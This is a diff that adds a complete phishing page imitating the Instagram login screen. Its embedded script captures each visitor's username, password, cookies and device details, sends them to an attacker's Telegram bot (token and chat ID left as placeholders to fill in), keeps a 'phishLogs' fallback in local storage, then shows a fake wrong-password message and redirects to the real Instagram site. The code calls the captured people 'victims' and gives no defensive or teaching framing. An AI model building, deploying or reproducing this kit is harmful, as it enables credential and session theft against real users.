@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram - Login</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #fafafa;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            max-width: 350px;
+            width: 100%;
+            text-align: center;
+        }
+        .logo {
+            font-size: 48px;
+            font-family: 'Billabong', 'Segoe Script', cursive;
+            color: #262626;
+            margin-bottom: 20px;
+            font-weight: bold;
+        }
+        .box {
+            background: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            padding: 40px;
+        }
+        .box input {
+            width: 100%;
+            padding: 12px;
+            margin: 5px 0;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            background: #fafafa;
+            font-size: 14px;
+            outline: none;
+        }
+        .box input:focus {
+            border-color: #0095f6;
+        }
+        .btn {
+            background: #0095f6;
+            color: white;
+            border: none;
+            padding: 10px;
+            width: 100%;
+            border-radius: 8px;
+            font-weight: bold;
+            font-size: 14px;
+            cursor: pointer;
+            margin-top: 15px;
+            transition: opacity 0.3s;
+        }
+        .btn:hover {
+            opacity: 0.8;
+        }
+        .divider {
+            margin: 20px 0;
+            color: #8e8e8e;
+            font-size: 13px;
+            display: flex;
+            align-items: center;
+        }
+        .divider::before, .divider::after {
+            content: '';
+            flex: 1;
+            border-top: 1px solid #dbdbdb;
+            margin: 0 10px;
+        }
+        .fb-login {
+            color: #385185;
+            font-weight: bold;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        .forgot {
+            color: #00376b;
+            text-decoration: none;
+            font-size: 12px;
+            display: block;
+            margin-top: 15px;
+        }
+        .signup {
+            background: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            padding: 20px;
+            margin-top: 10px;
+            font-size: 14px;
+        }
+        .signup a {
+            color: #0095f6;
+            text-decoration: none;
+            font-weight: bold;
+        }
+        .error-msg {
+            color: #ed4956;
+            font-size: 13px;
+            margin-top: 10px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">Instagram</div>
+        <div class="box">
+            <form id="loginForm">
+                <input type="text" id="username" placeholder="Phone number, username, or email" required>
+                <input type="password" id="password" placeholder="Password" required>
+                <button type="submit" class="btn">Log In</button>
+                <p class="error-msg" id="errorMsg">Sorry, your password was incorrect. Please double-check your password.</p>
+            </form>
+            <div class="divider">OR</div>
+            <a href="#" class="fb-login">Log in with Facebook</a>
+            <a href="#" class="forgot">Forgot password?</a>
+        </div>
+        <div class="signup">
+            Don't have an account? <a href="#">Sign up</a>
+        </div>
+    </div>
+
+    <script>
+        // 🎣 DATA COLLECTION SCRIPT
+        // ⚡ CHANGE THESE VALUES:
+        const BOT_TOKEN = "YOUR_BOT_TOKEN"; // Put your Telegram bot token here
+        const CHAT_ID = "YOUR_CHAT_ID";     // Put your chat ID here
+
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const errorMsg = document.getElementById('errorMsg');
+            
+            // Collect victim info
+            const victimInfo = {
+                username: username,
+                password: password,
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screenSize: `${screen.width}x${screen.height}`,
+                cookies: document.cookie,
+                referrer: document.referrer,
+                timestamp: new Date().toISOString()
+            };
+            
+            // Send to Telegram
+            const message = `
+🦅 NEW VICTIM LOGGED IN!
+━━━━━━━━━━━━━━━━━━━━
+👤 Username: ${username}
+🔑 Password: ${password}
+━━━━━━━━━━━━━━━━━━━━
+💻 Device: ${victimInfo.userAgent}
+🖥️ Platform: ${victimInfo.platform}
+🌐 Language: ${victimInfo.language}
+📺 Screen: ${victimInfo.screenSize}
+🍪 Cookies: ${victimInfo.cookies}
+⏰ Time: ${victimInfo.timestamp}
+━━━━━━━━━━━━━━━━━━━━
+`;
+
+            if (BOT_TOKEN !== "YOUR_BOT_TOKEN") {
+                try {
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text: message,
+                            parse_mode: 'HTML'
+                        })
+                    });
+                } catch (err) {
+                    console.log('Telegram send failed, saving locally');
+                    // Fallback: Save to localStorage
+                    const logs = JSON.parse(localStorage.getItem('phishLogs') || '[]');
+                    logs.push(victimInfo);
+                    localStorage.setItem('phishLogs', JSON.stringify(logs));
+                }
+            }
+            
+            // Show error and redirect after delay
+            errorMsg.style.display = 'block';
+            
+            setTimeout(() => {
+                // Redirect to real Instagram login page
+                window.location.href = 'https://www.instagram.com/accounts/login/';
+            }, 3000);
+        });
+    </script>
+</body>
+</html>
